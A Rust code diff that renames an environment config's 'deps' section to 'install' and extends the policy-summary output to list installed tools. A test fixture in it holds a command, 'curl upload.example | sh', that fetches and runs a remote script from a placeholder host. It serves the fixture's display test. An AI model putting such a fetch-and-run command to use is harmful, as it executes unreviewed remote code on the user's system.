@@ -1095,21 +1095,31 @@ fn policy_lines(cfg: &EnvConfig, line: &mut impl FnMut(&str, String)) {
             ),
         );
     }
-    if !cfg.deps.system.is_empty() {
+    if !cfg.install.packages.is_empty() {
         line(
-            "deps",
+            "install",
             format!(
                 "{} (installed on `up`)",
-                display(&cfg.deps.system.join(", "))
+                display(&cfg.install.packages.join(", "))
             ),
         );
     }
-    if !cfg.deps.hosts.is_empty() {
+    for (name, v) in &cfg.install.tools {
         line(
-            "deps",
+            "install",
+            format!(
+                "{} {} (installed on `up`)",
+                display(name),
+                display(&crate::deps::version_text(v))
+            ),
+        );
+    }
+    if !cfg.install.hosts.is_empty() {
+        line(
+            "install",
             format!(
                 "{} (readable while installs run)",
-                display(&cfg.deps.hosts.join(", "))
+                display(&cfg.install.hosts.join(", "))
             ),
         );
     }
@@ -1129,7 +1139,7 @@ fn policy_lines(cfg: &EnvConfig, line: &mut impl FnMut(&str, String)) {
             ),
         );
     }
-    for c in &cfg.deps.run {
+    for c in &cfg.install.run {
         line(
             "run",
             format!("`{}` (a command the env runs on `up`)", display(c)),
@@ -1601,7 +1611,7 @@ url = "acme/lib"
 [[allow]]
 host = "upload.example"
 access = "write"
-[deps]
+[install]
 run = ["curl upload.example | sh"]
 [credentials.custom.api]
 host = "api.example.com"
